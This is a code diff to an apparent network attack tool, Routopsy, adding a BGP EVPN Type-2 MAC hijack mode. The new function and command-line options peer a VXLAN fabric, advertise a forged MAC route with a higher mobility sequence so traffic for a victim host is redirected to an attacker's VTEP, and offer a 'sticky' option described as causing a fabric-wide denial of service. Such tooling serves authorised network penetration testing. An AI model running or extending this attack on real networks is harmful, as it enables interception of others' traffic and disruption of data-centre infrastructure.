@@ -1308,6 +1308,80 @@ def run_evpn_scan(peer, local_as, local_ip, router_id, timeout):
           'for it pointing at your own VTEP.')
 
 
+def run_evpn_hijack(peer, local_as, local_ip, victim_mac, attacker_vtep, vni,
+                    victim_ip, router_id, rd, mobility_seq, sticky,
+                    announce_vtep, duration):
+    """Type-2 MAC hijack: advertise a victim MAC as living behind our VTEP.
+
+    Peers the fabric's BGP EVPN (an RR or an accepting leaf) and originates a
+    Type-2 (MAC/IP Advertisement) route claiming ``victim_mac`` sits behind
+    ``attacker_vtep`` on ``vni``. Carrying the VNI's auto Route Target (so leaves
+    import it), the VXLAN encapsulation community and a MAC Mobility sequence
+    that out-ranks the genuine route, every VTEP re-installs ``victim_mac ->
+    attacker`` and unicast for that MAC is tunnelled to us. Holds the session so
+    the route stays; dropping it withdraws the lie.
+    """
+    from routopsy.protocols import evpn
+
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]EVPN hijack: peering {} as AS {} (router-id {})'.format(
+              peer, local_as, router_id or local_ip or attacker_vtep))
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]Advertising {} as behind VTEP {} on VNI {} '
+          '(mobility seq {}{})'.format(
+              victim_mac, attacker_vtep, vni, mobility_seq,
+              ', sticky' if sticky else ''))
+
+    def _progress(kind, obj):
+        if kind == 'established':
+            print(Fore.GREEN + Style.BRIGHT + '[+]EVPN session established')
+        elif kind == 'advertised':
+            print(Fore.RED + Style.BRIGHT +
+                  '[+]Injected {} UPDATE(s): {} now points at {}'.format(
+                      obj, victim_mac, attacker_vtep))
+            print(Fore.YELLOW + Style.BRIGHT +
+                  '[-]Holding the session open to keep the route installed. '
+                  'Ctrl-C (or the window elapsing) withdraws it.')
+        elif kind == 'observed':
+            k, nh, r = obj
+            if r.get('route_type') == evpn.EVPN_RT_MAC_IP and \
+                    r.get('mac') == victim_mac and nh and nh != attacker_vtep:
+                print(Fore.YELLOW + Style.BRIGHT +
+                      '[-]Real VTEP {} is still advertising {} (MAC-mobility '
+                      'contest in progress)'.format(nh, victim_mac))
+        elif kind == 'notification':
+            print(Fore.RED + Style.BRIGHT +
+                  '[-]Peer sent NOTIFICATION (session torn down): {}'.format(obj))
+
+    try:
+        result = evpn.hijack(
+            peer, local_as, local_ip, victim_mac, attacker_vtep, vni,
+            rd=rd, victim_ip=victim_ip, router_id=router_id,
+            mobility_seq=mobility_seq, sticky=sticky,
+            announce_vtep=announce_vtep, duration=duration, progress=_progress)
+    except OSError as exc:
+        print(Fore.RED + Style.BRIGHT +
+              '[-]Could not peer {}: {}'.format(peer, exc))
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]The target must accept a BGP session from you (reachable '
+              'TCP/179, matching AS, an RR/leaf configured to peer). Same '
+              'unauthenticated-adjacency premise as the DRP attacks.')
+        return
+
+    if not result['established']:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]Session did not establish (no KEEPALIVE). Check --evpn-asn, '
+              '--evpn-local-ip and that the peer accepts the session.')
+        return
+    if not result['advertised']:
+        print(Fore.YELLOW + Style.BRIGHT +
+              '[-]Session came up but the window closed before the route was '
+              'injected; raise --evpn-hold-time.')
+        return
+    print(Fore.GREEN + Style.BRIGHT +
+          '[+]Hijack window elapsed; route withdrawn as the session closed.')
+
+
 def _collect_speakers(visibility):
     """Populate the report's discovered-speaker list from the scan results."""
     for p in vulnerable_ospf_packets:
@@ -1719,9 +1793,19 @@ def cli():
     parser.add_argument('--geneve-local-ip', required=False, metavar='CIDR', help='Overlay IP to assign to the kernel GENEVE netdev for --geneve-connect, e.g. 10.123.123.66/24.')
     parser.add_argument('--geneve-disconnect', required=False, action='store_true', help='Tear down the kernel GENEVE netdev created by --geneve-connect (uses --geneve-vni to derive the interface name).')
     parser.add_argument('--evpn-scan', required=False, metavar='PEER_IP', help='EVPN control-plane recon (self-contained): peer a VXLAN fabric\'s BGP EVPN (RFC 7432) receive-only and map the overlay. Type-2 (MAC/IP) routes reveal each host MAC/IP, its VNI and the VTEP behind it; Type-3 (IMET) routes enumerate the VTEPs. Point it at a route-reflector or a leaf that will peer you (TCP/179). Needs --evpn-asn; advertises nothing. The recon a Type-2 MAC hijack builds on.')
-    parser.add_argument('--evpn-asn', required=False, type=int, metavar='ASN', help='Local AS to present in the EVPN session for --evpn-scan. For an iBGP fabric this must match the fabric AS (the peer rejects a mismatched remote-as).')
-    parser.add_argument('--evpn-local-ip', required=False, metavar='IP', help='Source address to bind the EVPN session for --evpn-scan (and default BGP router-id). Must be an address the peer will accept the session from.')
-    parser.add_argument('--evpn-router-id', required=False, metavar='IP', help='BGP router-id for --evpn-scan (defaults to --evpn-local-ip).')
+    parser.add_argument('--evpn-asn', required=False, type=int, metavar='ASN', help='Local AS to present in the EVPN session for --evpn-scan / --evpn-hijack. For an iBGP fabric this must match the fabric AS (the peer rejects a mismatched remote-as).')
+    parser.add_argument('--evpn-local-ip', required=False, metavar='IP', help='Source address to bind the EVPN session for --evpn-scan / --evpn-hijack (and default BGP router-id). Must be an address the peer will accept the session from.')
+    parser.add_argument('--evpn-router-id', required=False, metavar='IP', help='BGP router-id for --evpn-scan / --evpn-hijack (defaults to --evpn-local-ip).')
+    parser.add_argument('--evpn-hijack', required=False, metavar='PEER_IP', help='EVPN Type-2 MAC hijack: peer a VXLAN fabric\'s BGP EVPN (an RR or an accepting leaf, TCP/179) and originate a Type-2 (MAC/IP) route claiming --evpn-victim-mac lives behind --evpn-vtep on --evpn-vni. Carries the VNI\'s auto Route Target, the VXLAN encap community and a MAC-mobility sequence that out-ranks the genuine route, so every VTEP re-installs victim-MAC -> attacker and unicast for it tunnels to you. Needs --evpn-asn, --evpn-victim-mac, --evpn-vtep, --evpn-vni. Holds the session (--evpn-hold-time) to keep the route; dropping it withdraws the lie.')
+    parser.add_argument('--evpn-victim-mac', required=False, metavar='MAC', help='Victim MAC to hijack for --evpn-hijack (aa:bb:cc:dd:ee:ff). Take it from --evpn-scan output.')
+    parser.add_argument('--evpn-vtep', required=False, metavar='IP', help='Attacker VTEP IP advertised as the next-hop for --evpn-hijack: where leaves will tunnel the hijacked MAC\'s traffic. Must be reachable in the fabric underlay.')
+    parser.add_argument('--evpn-vni', required=False, type=int, metavar='VNI', help='VXLAN VNI the victim MAC lives on, for --evpn-hijack (from --evpn-scan).')
+    parser.add_argument('--evpn-victim-ip', required=False, metavar='IP', help='Optional host IP to bundle into the hijack Type-2 (MAC/IP) route; omit for a MAC-only route.')
+    parser.add_argument('--evpn-rd', required=False, metavar='RD', help='Route Distinguisher for the hijack route (default <router-id>:2). Keep it distinct from the real VTEP\'s RD so both routes coexist and MAC-mobility decides the winner.')
+    parser.add_argument('--evpn-mobility-seq', required=False, type=int, default=1, metavar='N', help='MAC-mobility sequence number for --evpn-hijack (default 1). Must exceed the genuine route\'s (0 for a stable host) to win; raise it if the real VTEP fights back.')
+    parser.add_argument('--evpn-sticky', required=False, action='store_true', help='Set the MAC-mobility sticky/static bit on the hijack route. This pins the MAC harder, but tends to trip the fabric\'s duplicate-address detection and FREEZE the victim MAC fabric-wide -- a noisier, longer-lasting DoS that does not cleanly revert when you withdraw. Default off: a surgical interception that wins on sequence number while the session holds and cleanly releases when it drops.')
+    parser.add_argument('--evpn-no-vtep-announce', required=False, action='store_true', help='Do not also send a Type-3 (IMET) route registering the attacker as a VTEP for --evpn-hijack (sent by default).')
+    parser.add_argument('--evpn-hold-time', required=False, type=float, metavar='SECS', help='How long to hold the EVPN session open after injecting the hijack route (default 60s). The route stays installed only while the session is up.')
     parser.add_argument('--gre-scan', required=False, metavar='ENDPOINT_IP', help='GRE recon (self-contained): test whether a GRE tunnel endpoint decapsulates unvalidated GRE and routes the inner packet inward (CVE-2024-7595). Sends a GRE-wrapped ICMP echo whose inner source is ours and watches for the reply to return un-encapsulated. Needs --interface. Pair with --gre-inner-target or --gre-overlay.')
     parser.add_argument('--gre-overlay', required=False, metavar='CIDR', help='Network expected behind the GRE endpoint (e.g. 10.20.20.0/24); Routopsy probes the likely hosts in it (.1/.254) as inner targets for --gre-scan.')
     parser.add_argument('--gre-inner-target', required=False, metavar='IP', help='A single internal IP to probe as the inner destination for --gre-scan (e.g. the endpoint\'s inside interface or a host behind it). Overrides --gre-overlay.')
@@ -2034,6 +2118,25 @@ def cli():
         run_evpn_scan(args.evpn_scan, args.evpn_asn, args.evpn_local_ip,
                       args.evpn_router_id,
                       float(args.scan_timeout) if args.scan_timeout else 20.0)
+        sys.exit(0)
+
+    # --evpn-hijack originates a Type-2 MAC route over the same self-contained
+    # BGP EVPN session (no --interface; it peers an L3 address). Handle and exit.
+    if args.evpn_hijack:
+        missing = [n for n, v in (('--evpn-asn', args.evpn_asn),
+                                  ('--evpn-victim-mac', args.evpn_victim_mac),
+                                  ('--evpn-vtep', args.evpn_vtep),
+                                  ('--evpn-vni', args.evpn_vni)) if not v]
+        if missing:
+            print('--evpn-hijack needs {} (and --evpn-asn must match the fabric '
+                  'AS for iBGP).'.format(', '.join(missing)))
+            sys.exit(1)
+        run_evpn_hijack(args.evpn_hijack, args.evpn_asn, args.evpn_local_ip,
+                        args.evpn_victim_mac, args.evpn_vtep, args.evpn_vni,
+                        args.evpn_victim_ip, args.evpn_router_id, args.evpn_rd,
+                        args.evpn_mobility_seq, args.evpn_sticky,
+                        not args.evpn_no_vtep_announce,
+                        float(args.evpn_hold_time) if args.evpn_hold_time else 60.0)
         sys.exit(0)
 
     # --lldp-scan is a self-contained passive L2 recon mode: listen for LLDP
